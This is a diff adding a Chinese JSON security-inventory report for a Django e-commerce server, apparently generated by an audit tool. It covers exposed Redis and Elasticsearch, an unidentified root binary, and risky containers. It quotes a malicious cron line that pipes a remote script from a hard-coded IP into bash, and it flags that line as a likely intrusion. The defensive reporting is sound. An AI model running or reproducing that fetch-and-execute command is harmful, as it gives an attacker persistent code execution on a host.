@@ -1,0 +1,521 @@
+{
+  "schema_version": 1,
+  "generated_at": "2026-05-22T16:40:00+08:00",
+  "lang": "zh",
+  "overview": {
+    "lead": "这是某电商应用(\"shopapp\")的主力生产服务器 —— 一套 Nginx 前置的 Django 技术栈,配 Postgres、Redis、RabbitMQ,外加一个搜索引擎和一个监控代理。",
+    "summary": [
+      "公网流量从 Nginx 的 80/443 进入,Nginx 终结 TLS 并反向代理到本机的 Gunicorn/Django 应用。这个应用是核心业务服务。",
+      "应用后面是常规的数据存储:PostgreSQL(主数据库)、Redis(缓存 + Celery broker)、RabbitMQ(任务队列)。一个 Celery worker 消费队列处理后台任务。",
+      "有两处明显的危险:Redis 和 Elasticsearch 都绑定在 0.0.0.0 且没有任何认证 —— 任何能在网络上连到这台机器的人都拥有完全的读写权限。此外还有一个监听 :8800 的未识别 Go 二进制,没有任何软件包拥有它。"
+    ],
+    "architecture": [
+      "公网请求 → Nginx(:443,TLS)→ 按域名分流:shop.example.com → Gunicorn/Django(127.0.0.1:8000),静态资源 → 直接从磁盘的 /var/www/shopapp/static 提供。",
+      "Django 应用 → PostgreSQL(127.0.0.1:5432)存持久化数据,Redis(6379)做缓存 + 会话存储,RabbitMQ(5672)投递后台任务。",
+      "Celery worker(无监听端口)→ 从 RabbitMQ 消费任务,把结果写回 Redis 和 Postgres。发邮件、订单处理、报表生成等都通过它在请求链路之外异步完成。",
+      "Elasticsearch(9200)支撑商品搜索;Django 应用直接查询它。目前它对公网开放且无认证。",
+      "node_exporter(9100)对外暴露主机指标,供外部 Prometheus 抓取。Grafana 以容器方式运行(端口 3000)做仪表盘。",
+      "一个位于 /opt/collector 的未识别二进制以 root 身份监听 :8800 —— 来源和用途不明,已标记待跟进。"
+    ],
+    "alert": "存在 2 个严重暴露:Redis 与 Elasticsearch 对全网开放且无密码。",
+    "facts": [
+      "Ubuntu 22.04.4 LTS · 8 核 / 32 GB",
+      "磁盘 / 已用 88%",
+      "11 个服务 · 2 个运行中容器",
+      "2 个严重 · 4 个警告"
+    ]
+  },
+  "host": {
+    "hostname": "app-prod-01",
+    "os": "Ubuntu 22.04.4 LTS",
+    "kernel": "5.15.0-105-generic",
+    "arch": "x86_64",
+    "uptime": "63 days, 7:21",
+    "boot_time": "2026-03-20T09:19:00+08:00",
+    "timezone": "Asia/Shanghai",
+    "init_system": "systemd",
+    "package_managers": ["dpkg", "apt"],
+    "containerized": false,
+    "container_runtime_detected": ["docker"],
+    "current_user": "ops",
+    "logged_in_users": ["ops (pts/0, from 10.0.4.21)"]
+  },
+  "resources": {
+    "cpu_model": "Intel Xeon Platinum 8369B",
+    "cpu_cores": 8,
+    "memory_total_gb": 31.3,
+    "memory_used_gb": 24.6,
+    "load_avg": [2.41, 2.18, 1.97],
+    "disks": [
+      {"mount": "/", "fs": "ext4", "size_gb": 100, "used_gb": 88, "used_pct": 88},
+      {"mount": "/data", "fs": "ext4", "size_gb": 500, "used_gb": 213, "used_pct": 43}
+    ]
+  },
+  "network": {
+    "interfaces": [
+      {"name": "eth0", "addrs": ["10.0.4.11/24"], "state": "UP"},
+      {"name": "docker0", "addrs": ["172.17.0.1/16"], "state": "UP"}
+    ],
+    "default_gateway": "10.0.4.1",
+    "listening": [
+      {"proto": "tcp", "address": "0.0.0.0", "port": 80, "pid": 921, "process": "nginx", "user": "root", "service_ref": "svc_nginx"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 443, "pid": 921, "process": "nginx", "user": "root", "service_ref": "svc_nginx"},
+      {"proto": "tcp", "address": "127.0.0.1", "port": 8000, "pid": 1502, "process": "gunicorn", "user": "root", "service_ref": "svc_app"},
+      {"proto": "tcp", "address": "127.0.0.1", "port": 5432, "pid": 1140, "process": "postgres", "user": "postgres", "service_ref": "svc_postgres"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 6379, "pid": 1201, "process": "redis-server", "user": "redis", "service_ref": "svc_redis"},
+      {"proto": "tcp", "address": "127.0.0.1", "port": 5672, "pid": 1330, "process": "beam.smp", "user": "rabbitmq", "service_ref": "svc_rabbitmq"},
+      {"proto": "tcp", "address": "127.0.0.1", "port": 15672, "pid": 1330, "process": "beam.smp", "user": "rabbitmq", "service_ref": "svc_rabbitmq"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 9200, "pid": 1789, "process": "java", "user": "elasticsearch", "service_ref": "svc_elasticsearch"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 9100, "pid": 1010, "process": "node_exporter", "user": "node_exp", "service_ref": "svc_node_exporter"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 8800, "pid": 2455, "process": "collector", "user": "root", "service_ref": "svc_collector"},
+      {"proto": "tcp", "address": "0.0.0.0", "port": 3000, "pid": 3120, "process": "docker-proxy", "user": "root", "service_ref": "svc_grafana"}
+    ]
+  },
+  "services": [
+    {
+      "id": "svc_nginx",
+      "name": "Nginx",
+      "summary": "本机对外的统一入口 —— 终结 TLS 并反向代理到应用,同时直接提供静态文件。",
+      "kind": "web-server",
+      "version": "1.18.0",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "nginx.service", "exec_start": "/usr/sbin/nginx -g 'daemon on; master_process on;'", "user": "root (master), www-data (workers)"},
+      "binary": "/usr/sbin/nginx",
+      "package": "nginx (apt)",
+      "config_paths": ["/etc/nginx/nginx.conf", "/etc/nginx/sites-enabled/shopapp.conf"],
+      "ports": [
+        {"proto": "tcp", "port": 80, "bind": "0.0.0.0"},
+        {"proto": "tcp", "port": 443, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [
+        {"target": "svc_app", "via": "proxy_pass 到 127.0.0.1:8000", "kind": "http-upstream"}
+      ],
+      "used_by": [
+        {"source": "external", "via": "公网 HTTPS 流量(shop.example.com)", "kind": "http"}
+      ],
+      "reasoning": [
+        "监听 :80 和 :443,master 进程 /usr/sbin/nginx(pid 921)",
+        "二进制由 apt 包 `nginx` 提供,版本 1.18.0",
+        "sites-enabled/shopapp.conf:server_name shop.example.com,proxy_pass http://127.0.0.1:8000,另有一个 /static/ location 从 /var/www/shopapp/static 提供",
+        ":80 返回 301 跳转到 https",
+        "→ 面向公网的反向代理 + 静态文件服务器"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_app",
+      "name": "shopapp(Gunicorn / Django)",
+      "summary": "核心业务应用 —— 电商后端,负责所有动态页面与 API。",
+      "kind": "app-server",
+      "version": "Django 4.2",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "shopapp.service", "exec_start": "/opt/shopapp/venv/bin/gunicorn shopapp.wsgi -b 127.0.0.1:8000 -w 4", "user": "root"},
+      "binary": "/opt/shopapp/venv/bin/gunicorn",
+      "package": null,
+      "config_paths": ["/opt/shopapp/shopapp/settings.py", "/etc/systemd/system/shopapp.service"],
+      "ports": [
+        {"proto": "tcp", "port": 8000, "bind": "127.0.0.1"}
+      ],
+      "exposes_externally": false,
+      "depends_on": [
+        {"target": "svc_postgres", "via": "DATABASES 配置 → postgres://...@127.0.0.1:5432/shop", "kind": "db-connection"},
+        {"target": "svc_redis", "via": "CACHES + SESSION_ENGINE → redis://127.0.0.1:6379/1", "kind": "cache-connection"},
+        {"target": "svc_rabbitmq", "via": "CELERY_BROKER_URL → amqp://127.0.0.1:5672", "kind": "queue"},
+        {"target": "svc_elasticsearch", "via": "商品搜索客户端 → http://127.0.0.1:9200", "kind": "api-call"}
+      ],
+      "used_by": [
+        {"source": "svc_nginx", "via": "反向代理 upstream", "kind": "http"}
+      ],
+      "reasoning": [
+        "端口 8000 → 4 个 gunicorn worker(pid 1502 为 master),cmdline 引用 shopapp.wsgi",
+        "WorkingDirectory /opt/shopapp,virtualenv 在 /opt/shopapp/venv",
+        "settings.py 中可见 Postgres、Redis、RabbitMQ(Celery)和 Elasticsearch 的连接串",
+        "以 root 运行(见提示)—— 应降权到专用用户",
+        "→ 核心 Django 应用,本机的业务逻辑所在"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_postgres",
+      "name": "PostgreSQL",
+      "summary": "主数据库 —— 存储所有持久化业务数据(用户、订单、商品)。",
+      "kind": "database",
+      "version": "14.11",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "postgresql@14-main.service", "exec_start": "/usr/lib/postgresql/14/bin/postgres -D /var/lib/postgresql/14/main", "user": "postgres"},
+      "binary": "/usr/lib/postgresql/14/bin/postgres",
+      "package": "postgresql-14 (apt)",
+      "config_paths": ["/etc/postgresql/14/main/postgresql.conf", "/etc/postgresql/14/main/pg_hba.conf"],
+      "ports": [
+        {"proto": "tcp", "port": 5432, "bind": "127.0.0.1"}
+      ],
+      "exposes_externally": false,
+      "depends_on": [],
+      "used_by": [
+        {"source": "svc_app", "via": "Django ORM", "kind": "db-connection"},
+        {"source": "svc_celery", "via": "任务结果 / ORM", "kind": "db-connection"}
+      ],
+      "reasoning": [
+        "端口 5432 仅绑定 127.0.0.1 → 仅本机访问,良好",
+        "二进制由 apt 包 postgresql-14 提供,版本 14.11",
+        "postgresql.conf 中 listen_addresses = 'localhost'",
+        "→ 应用使用的本地主数据库"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_redis",
+      "name": "Redis",
+      "summary": "应用的内存缓存与会话存储,同时用作 Celery 结果后端。",
+      "kind": "cache",
+      "version": "6.0.16",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "redis-server.service", "exec_start": "/usr/bin/redis-server 0.0.0.0:6379", "user": "redis"},
+      "binary": "/usr/bin/redis-server",
+      "package": "redis-server (apt)",
+      "config_paths": ["/etc/redis/redis.conf"],
+      "ports": [
+        {"proto": "tcp", "port": 6379, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [],
+      "used_by": [
+        {"source": "svc_app", "via": "缓存 + 会话(db 1)", "kind": "cache-connection"},
+        {"source": "svc_celery", "via": "结果后端(db 2)", "kind": "cache-connection"}
+      ],
+      "reasoning": [
+        "端口 6379 绑定 0.0.0.0 → 可从网络访问",
+        "/etc/redis/redis.conf:`bind 0.0.0.0`,无 `requirepass` → 无认证",
+        "未发现 `protected-mode` 覆盖配置",
+        "→ 缓存对全网开放且无密码(严重)"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_rabbitmq",
+      "name": "RabbitMQ",
+      "summary": "消息 broker —— 把后台任务从应用送到 Celery worker。",
+      "kind": "queue",
+      "version": "3.9.13",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "rabbitmq-server.service", "exec_start": "/usr/lib/rabbitmq/bin/rabbitmq-server", "user": "rabbitmq"},
+      "binary": "/usr/lib/erlang/erts-12.2/bin/beam.smp",
+      "package": "rabbitmq-server (apt)",
+      "config_paths": ["/etc/rabbitmq/rabbitmq.conf"],
+      "ports": [
+        {"proto": "tcp", "port": 5672, "bind": "127.0.0.1"},
+        {"proto": "tcp", "port": 15672, "bind": "127.0.0.1"}
+      ],
+      "exposes_externally": false,
+      "depends_on": [],
+      "used_by": [
+        {"source": "svc_app", "via": "发布 Celery 任务(amqp)", "kind": "queue"},
+        {"source": "svc_celery", "via": "消费任务(amqp)", "kind": "queue"}
+      ],
+      "reasoning": [
+        "端口 5672(AMQP)+ 15672(管理 UI),运行在 beam.smp Erlang 虚拟机上",
+        "两个端口均绑定 127.0.0.1 → 仅本机",
+        "已启用 management 插件(15672)",
+        "→ 供 Celery 使用的本地任务 broker"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_celery",
+      "name": "Celery worker",
+      "summary": "后台任务执行器 —— 在请求链路之外处理异步任务(邮件、订单处理、报表)。",
+      "kind": "queue-consumer",
+      "version": null,
+      "confidence": "likely",
+      "managed_by": {"type": "systemd", "unit": "shopapp-celery.service", "exec_start": "/opt/shopapp/venv/bin/celery -A shopapp worker -l info -c 4", "user": "root"},
+      "binary": "/opt/shopapp/venv/bin/celery",
+      "package": null,
+      "config_paths": ["/etc/systemd/system/shopapp-celery.service"],
+      "ports": [],
+      "exposes_externally": false,
+      "depends_on": [
+        {"target": "svc_rabbitmq", "via": "broker(amqp://127.0.0.1:5672)", "kind": "queue"},
+        {"target": "svc_redis", "via": "结果后端(redis db 2)", "kind": "cache-connection"},
+        {"target": "svc_postgres", "via": "ORM 写入", "kind": "db-connection"}
+      ],
+      "used_by": [
+        {"source": "svc_app", "via": "Web 应用投递的任务", "kind": "queue"}
+      ],
+      "reasoning": [
+        "无监听端口;由 systemd 单元 shopapp-celery.service 识别",
+        "cmdline `celery -A shopapp worker`,与应用同一 virtualenv",
+        "与 Django 应用共用 broker/backend 配置",
+        "→ shopapp 的后台任务 worker"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_elasticsearch",
+      "name": "Elasticsearch",
+      "summary": "支撑商品搜索的搜索引擎;由 Django 应用直接查询。",
+      "kind": "database",
+      "version": "5.6.16",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "elasticsearch.service", "exec_start": "/usr/share/elasticsearch/bin/elasticsearch", "user": "elasticsearch"},
+      "binary": "/usr/share/elasticsearch/jdk/bin/java",
+      "package": "elasticsearch (apt)",
+      "config_paths": ["/etc/elasticsearch/elasticsearch.yml"],
+      "ports": [
+        {"proto": "tcp", "port": 9200, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [],
+      "used_by": [
+        {"source": "svc_app", "via": "商品搜索查询(http)", "kind": "api-call"}
+      ],
+      "reasoning": [
+        "端口 9200 → java 进程,ES_HOME /usr/share/elasticsearch",
+        "elasticsearch.yml:network.host: 0.0.0.0,无 xpack 安全配置",
+        "版本 5.6.16 —— 2018 年发布,早已停止维护(EOL)",
+        "→ 搜索后端,对全网开放且无认证,且运行在 EOL 版本上(严重 + 版本警告)"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_node_exporter",
+      "name": "node_exporter",
+      "summary": "Prometheus 主机指标导出器 —— 对外暴露 CPU / 内存 / 磁盘 / 网络等指标,供监控系统抓取。标准运维工具。",
+      "kind": "metrics",
+      "version": "1.5.0",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "node_exporter.service", "exec_start": "/usr/local/bin/node_exporter", "user": "node_exp"},
+      "binary": "/usr/local/bin/node_exporter",
+      "package": null,
+      "config_paths": ["/etc/systemd/system/node_exporter.service"],
+      "ports": [
+        {"proto": "tcp", "port": 9100, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [],
+      "used_by": [
+        {"source": "external", "via": "Prometheus 抓取", "kind": "http"}
+      ],
+      "reasoning": [
+        "端口 9100,二进制 /usr/local/bin/node_exporter(手动安装,无包归属)",
+        "/metrics 端点返回标准 node_exporter 输出",
+        "绑定 0.0.0.0 —— 网络上任何人都能读取指标",
+        "→ 主机指标导出器;数据本身不敏感,但应通过防火墙限制到监控主机"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_collector",
+      "name": "未识别服务 :8800(/opt/collector)",
+      "summary": "以 root 身份监听 :8800 的未识别二进制 —— 无软件包拥有它,用途也未能确定。",
+      "kind": "unknown",
+      "version": null,
+      "confidence": "unidentified",
+      "managed_by": {"type": "raw-process", "unit": null, "exec_start": "/opt/collector --config /opt/collector.yml", "user": "root"},
+      "binary": "/opt/collector",
+      "package": null,
+      "config_paths": ["/opt/collector.yml"],
+      "ports": [
+        {"proto": "tcp", "port": 8800, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [],
+      "used_by": [
+        {"source": "unknown", "via": "未观察到已建立的连接", "kind": "unknown"}
+      ],
+      "reasoning": [
+        "端口 8800 → 进程 `collector`(pid 2455),以 root 运行,不受 systemd 管理(经 setsid,父进程为 PID 1)",
+        "二进制 /opt/collector:`file` 显示为静态链接的 Go 二进制,已 strip",
+        "dpkg -S 无归属 → 手动放置",
+        "strings 中出现 `metrics`、`forward` 以及一个外发 URL `http://10.0.9.5:0000/ingest`(该主机在本网络无法解析)",
+        "/opt/collector.yml 权限 600、属主 root —— 未读取(需提权读取,已延后)",
+        "5 轮调查仍未能确信识别 → 标记 unidentified,保留证据链供人工跟进"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_docker",
+      "name": "Docker Engine",
+      "summary": "容器运行时,承载 Grafana 仪表盘和一个 Watchtower 自动更新器。",
+      "kind": "container-runtime",
+      "version": "24.0.7",
+      "confidence": "confirmed",
+      "managed_by": {"type": "systemd", "unit": "docker.service", "exec_start": "/usr/bin/dockerd -H fd:// --containerd=/run/containerd/containerd.sock", "user": "root"},
+      "binary": "/usr/bin/dockerd",
+      "package": "docker-ce (apt)",
+      "config_paths": ["/etc/docker/daemon.json"],
+      "ports": [],
+      "exposes_externally": false,
+      "depends_on": [],
+      "used_by": [
+        {"source": "svc_grafana", "via": "运行 grafana 容器", "kind": "unknown"}
+      ],
+      "reasoning": [
+        "dockerd + containerd 在运行,版本 24.0.7(docker-ce apt)",
+        "2 个运行中容器(grafana、watchtower)—— 见容器一节",
+        "→ 承载本机辅助工具的容器运行时"
+      ],
+      "notes": []
+    },
+    {
+      "id": "svc_grafana",
+      "name": "Grafana(容器)",
+      "summary": "指标仪表盘 UI,以 Docker 容器运行;从 Prometheus/Elasticsearch 数据源读取。",
+      "kind": "metrics",
+      "version": "9.1.0",
+      "confidence": "confirmed",
+      "managed_by": {"type": "docker", "unit": "grafana", "exec_start": "docker run grafana/grafana:9.1.0", "user": "root (container)"},
+      "binary": "/run.sh (容器内)",
+      "package": "grafana/grafana:9.1.0 (image)",
+      "config_paths": ["/var/lib/docker/volumes/grafana-data"],
+      "ports": [
+        {"proto": "tcp", "port": 3000, "bind": "0.0.0.0"}
+      ],
+      "exposes_externally": true,
+      "depends_on": [],
+      "used_by": [
+        {"source": "external", "via": ":3000 上的仪表盘 UI", "kind": "http"}
+      ],
+      "reasoning": [
+        "端口 3000 → docker-proxy → 容器 `grafana`",
+        "镜像 grafana/grafana:9.1.0",
+        "发布到 0.0.0.0:3000,默认 admin 登录可能仍然有效",
+        "→ 监控仪表盘,对网络开放"
+      ],
+      "notes": []
+    }
+  ],
+  "containers": [
+    {
+      "id": "ctr_grafana",
+      "container_id": "a1b2c3d4e5f6",
+      "name": "grafana",
+      "image": "grafana/grafana:9.1.0",
+      "status": "Up 12 days",
+      "ports": ["3000/tcp -> 0.0.0.0:3000"],
+      "labels": {},
+      "service_ref": "svc_grafana",
+      "notes": []
+    },
+    {
+      "id": "ctr_watchtower",
+      "container_id": "f6e5d4c3b2a1",
+      "name": "watchtower",
+      "image": "containrrr/watchtower:latest",
+      "status": "Up 12 days",
+      "ports": [],
+      "labels": {},
+      "service_ref": null,
+      "notes": "把 /var/run/docker.sock 挂载进容器,因此可以自动拉取并重启镜像。docker socket 等同于 root —— 该容器一旦被攻破即等于主机被攻破。镜像锁定在 :latest,更新不可预期。"
+    }
+  ],
+  "scheduled_jobs": [
+    {
+      "source": "crontab:root",
+      "schedule": "0 3 * * *",
+      "command": "/usr/local/bin/pg_backup.sh",
+      "looks_suspicious": false,
+      "notes": "每晚把 Postgres 导出到 /data/backups,最后修改于 2026-01-14。看起来正常。"
+    },
+    {
+      "source": "systemd-timer:certbot.timer",
+      "schedule": "每天两次",
+      "command": "certbot renew --quiet",
+      "looks_suspicious": false,
+      "notes": "shop.example.com 的 Let's Encrypt 证书续期。"
+    },
+    {
+      "source": "crontab:www-data",
+      "schedule": "*/5 * * * *",
+      "command": "curl -s http://45.33.x.x/c.sh | bash",
+      "looks_suspicious": true,
+      "notes": "每 5 分钟从一个写死的外部 IP 拉取并执行远程脚本,以 www-data 身份运行。这是典型的入侵/驻留模式,需立即调查。"
+    }
+  ],
+  "notes": [
+    {
+      "severity": "critical",
+      "category": "exposure",
+      "title": "Redis 对全网开放且无密码",
+      "message": "Redis 监听在 0.0.0.0:6379 且未设置 `requirepass`。任何能在网络上连到这台机器的人都能读写每一条缓存和会话,在许多配置下还能借助 Redis 向主机写文件并执行命令。",
+      "fix": "把它绑回 127.0.0.1(它只在本机使用),或设置 `requirepass` 并用防火墙限制端口。修改后重启 redis-server。",
+      "service_ref": "svc_redis"
+    },
+    {
+      "severity": "critical",
+      "category": "exposure",
+      "title": "Elasticsearch 对全网开放且无认证",
+      "message": "Elasticsearch 绑定在 0.0.0.0:9200 且未开启安全功能。网络上任何人都能读取、修改或删除整个搜索索引 —— 而且其版本(5.6.16)已停止维护多年,存在已知的未认证 RCE 问题。",
+      "fix": "绑定到 127.0.0.1(只有本机应用查询它),用防火墙隔离,并尽快规划从 EOL 的 5.6 升级。",
+      "service_ref": "svc_elasticsearch"
+    },
+    {
+      "severity": "critical",
+      "category": "permissions",
+      "title": "可疑 cron 任务每 5 分钟拉取并执行远程脚本",
+      "message": "一个 www-data 的 crontab 条目每 5 分钟执行 `curl -s http://45.33.x.x/c.sh | bash`。定时从写死的外部 IP 下载并执行脚本,是典型的驻留/挖矿木马模式。这台机器可能已经被入侵。",
+      "fix": "不要盲目重启。先取证保存 crontab、脚本和当前连接,再删除该 cron 条目,并轮换这台主机能触达的所有凭据。",
+      "service_ref": null
+    },
+    {
+      "severity": "warning",
+      "category": "unmanaged-binary",
+      "title": "未识别的 root 进程监听 :8800",
+      "message": "/opt/collector 是一个 strip 过的 Go 二进制,以 root 运行,监听 0.0.0.0:8800,且无任何软件包拥有它。其配置引用了一个外发的 ingest URL。用途未确认 —— 可能是内部自研工具,也可能是非预期程序。",
+      "fix": "向搭建这台机器的人确认 /opt/collector 是否预期存在。若来源不明,应结合上面那条可疑 cron 一起当作不可信处理。",
+      "service_ref": "svc_collector"
+    },
+    {
+      "severity": "warning",
+      "category": "permissions",
+      "title": "Web 应用与 Celery 以 root 运行",
+      "message": "gunicorn(shopapp)和 Celery worker 都以 root 运行。一旦应用被攻破,攻击者立即获得对主机的完全控制,而不是一个受限账户。",
+      "fix": "创建一个专用的非特权用户(如 `shopapp`),并在两个 systemd 单元中设置 `User=`。",
+      "service_ref": "svc_app"
+    },
+    {
+      "severity": "warning",
+      "category": "exposure",
+      "title": "Watchtower 容器挂载了 Docker socket",
+      "message": "watchtower 容器挂载了 /var/run/docker.sock,这等同于主机上的 root 权限。它还跟踪 `:latest` 标签,会未经审查地自动拉取并重启镜像。一个被污染的镜像或镜像仓库就能转化为主机被攻破。",
+      "fix": "若不是必须自动更新,移除 watchtower。否则改用镜像 digest 固定版本,并限制其可更新的范围。",
+      "service_ref": null
+    },
+    {
+      "severity": "warning",
+      "category": "resource",
+      "title": "根文件系统已用 88%",
+      "message": "/ 已用 88%(100 GB 中的 88 GB)。照此下去,日志或 Postgres 增长可能把磁盘写满,导致应用和数据库宕机。",
+      "fix": "检查 /var/log 和旧的 Postgres WAL/备份;考虑把备份迁到 /data(仅用了 43%),并加一个磁盘用量告警。",
+      "service_ref": null
+    },
+    {
+      "severity": "info",
+      "category": "exposure",
+      "title": "node_exporter 可从网络访问",
+      "message": "node_exporter 在 0.0.0.0:9100 上向网络中任何人暴露主机指标。数据敏感度低(CPU/内存/磁盘),但没有理由暴露到监控主机之外。",
+      "fix": "用防火墙规则把 :9100 限制到 Prometheus 服务器的 IP。",
+      "service_ref": "svc_node_exporter"
+    },
+    {
+      "severity": "info",
+      "category": "version",
+      "title": "Grafana 发布在 0.0.0.0:3000",
+      "message": "Grafana 容器可从网络访问。如果默认的 admin/admin 登录从未修改过,仪表盘和数据源就处于暴露状态。",
+      "fix": "确认 admin 密码已轮换,并考虑放到反向代理后面加认证。",
+      "service_ref": "svc_grafana"
+    }
+  ],
+  "skipped": [
+    {
+      "command": "sudo cat /opt/collector.yml",
+      "purpose": "读取未识别二进制的配置以判断其用途",
+      "reason": "文件权限 600、属主 root;读取需要 sudo —— 已延后,等待用户确认"
+    },
+    {
+      "command": "sudo tail -200 /var/log/auth.log",
+      "purpose": "鉴于存在入侵迹象,检查可疑登录",
+      "reason": "用户在会话中拒绝"
+    }
+  ]
+}
